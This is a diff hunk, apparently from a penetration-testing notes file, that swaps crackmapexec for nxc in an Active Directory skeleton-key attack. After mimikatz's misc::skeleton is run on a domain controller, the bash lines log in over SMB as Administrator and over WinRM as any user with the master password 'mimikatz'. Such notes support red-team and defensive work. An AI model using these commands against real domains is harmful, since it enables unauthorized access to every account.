@@ -39,7 +39,7 @@ mimikatz # misc::skeleton
 
 ```bash
 # Now authenticate as any user with password "mimikatz"
-crackmapexec smb <dc_ip> -u Administrator -p 'mimikatz'
+nxc smb <dc_ip> -u Administrator -p 'mimikatz'
 evil-winrm -i <dc_ip> -u anyuser -p 'mimikatz'
 ```
 
